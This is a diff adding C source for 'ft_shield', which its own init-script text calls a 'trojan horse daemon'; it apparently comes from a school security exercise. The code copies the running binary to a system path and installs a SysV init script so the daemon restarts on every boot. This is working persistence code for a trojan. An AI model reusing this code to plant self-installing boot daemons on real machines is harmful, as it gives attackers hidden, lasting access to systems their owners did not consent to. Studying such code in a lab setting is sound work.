@@ -1,0 +1,142 @@
+#include "ft_shield.h"
+
+static const char *init_script_content = 
+"#!/bin/sh\n"
+"### BEGIN INIT INFO\n"
+"# Provides:          ft_shield\n"
+"# Required-Start:    $local_fs $network $syslog\n"
+"# Required-Stop:     $local_fs $network $syslog\n"
+"# Default-Start:     2 3 4 5\n"
+"# Default-Stop:      0 1 6\n"
+"# Short-Description: ft_shield daemon\n"
+"# Description:       ft_shield trojan horse daemon\n"
+"### END INIT INFO\n"
+"\n"
+"NAME=ft_shield\n"
+"DAEMON=/bin/ft_shield\n"
+"PIDFILE=/var/run/ft_shield.pid\n"
+"LOCKFILE=/var/lock/ft_shield.lock\n"
+"\n"
+"start() {\n"
+"    if [ -f $PIDFILE ] && kill -0 $(cat $PIDFILE) 2>/dev/null; then\n"
+"        echo \"$NAME is already running.\"\n"
+"        return 1\n"
+"    fi\n"
+"    echo -n \"Starting $NAME: \"\n"
+"    $DAEMON >/dev/null 2>&1 &\n"
+"    sleep 1\n"
+"    if [ -f $PIDFILE ] && kill -0 $(cat $PIDFILE) 2>/dev/null; then\n"
+"        echo \"OK\"\n"
+"        return 0\n"
+"    else\n"
+"        echo \"FAIL\"\n"
+"        return 1\n"
+"    fi\n"
+"}\n"
+"\n"
+"stop() {\n"
+"    if [ ! -f $PIDFILE ] || ! kill -0 $(cat $PIDFILE) 2>/dev/null; then\n"
+"        echo \"$NAME is not running.\"\n"
+"        return 1\n"
+"    fi\n"
+"    echo -n \"Stopping $NAME: \"\n"
+"    kill $(cat $PIDFILE) 2>/dev/null\n"
+"    sleep 1\n"
+"    if kill -0 $(cat $PIDFILE) 2>/dev/null; then\n"
+"        kill -9 $(cat $PIDFILE) 2>/dev/null\n"
+"    fi\n"
+"    rm -f $PIDFILE $LOCKFILE\n"
+"    echo \"OK\"\n"
+"    return 0\n"
+"}\n"
+"\n"
+"status() {\n"
+"    if [ -f $PIDFILE ] && kill -0 $(cat $PIDFILE) 2>/dev/null; then\n"
+"        echo \"$NAME is running with PID $(cat $PIDFILE).\"\n"
+"        return 0\n"
+"    else\n"
+"        echo \"$NAME is not running.\"\n"
+"        return 1\n"
+"    fi\n"
+"}\n"
+"\n"
+"case \"$1\" in\n"
+"    start)\n"
+"        start\n"
+"        ;;\n"
+"    stop)\n"
+"        stop\n"
+"        ;;\n"
+"    restart)\n"
+"        stop\n"
+"        start\n"
+"        ;;\n"
+"    status)\n"
+"        status\n"
+"        ;;\n"
+"    *)\n"
+"        echo \"Usage: $0 {start|stop|restart|status}\"\n"
+"        exit 1\n"
+"        ;;\n"
+"esac\n"
+"\n"
+"exit 0\n";
+
+int install_binary(void)
+{
+    char current_path[4096];
+    ssize_t len = readlink("/proc/self/exe", current_path, sizeof(current_path) - 1);
+    if (len <= 0) {
+        return (-1);
+    }
+    current_path[len] = '\0';
+
+    if (strcmp(current_path, BINARY_PATH) == 0) {
+        return (0);
+    }
+
+    FILE *src = fopen(current_path, "rb");
+    if (!src) {
+        return (-1);
+    }
+
+    FILE *dst = fopen(BINARY_PATH, "wb");
+    if (!dst) {
+        fclose(src);
+        return (-1);
+    }
+
+    char buf[4096];
+    size_t n;
+    while ((n = fread(buf, 1, sizeof(buf), src)) > 0) {
+        fwrite(buf, 1, n, dst);
+    }
+
+    fclose(src);
+    fclose(dst);
+
+    chmod(BINARY_PATH, 0755);
+
+    return (0);
+}
+
+int install_init_script(void)
+{
+    FILE *f = fopen(INIT_SCRIPT_PATH, "w");
+    if (!f) {
+        return (-1);
+    }
+
+    fwrite(init_script_content, 1, strlen(init_script_content), f);
+    fclose(f);
+
+    chmod(INIT_SCRIPT_PATH, 0755);
+
+    return (0);
+}
+
+int uninstall_init_script(void)
+{
+    unlink(INIT_SCRIPT_PATH);
+    return (0);
+}
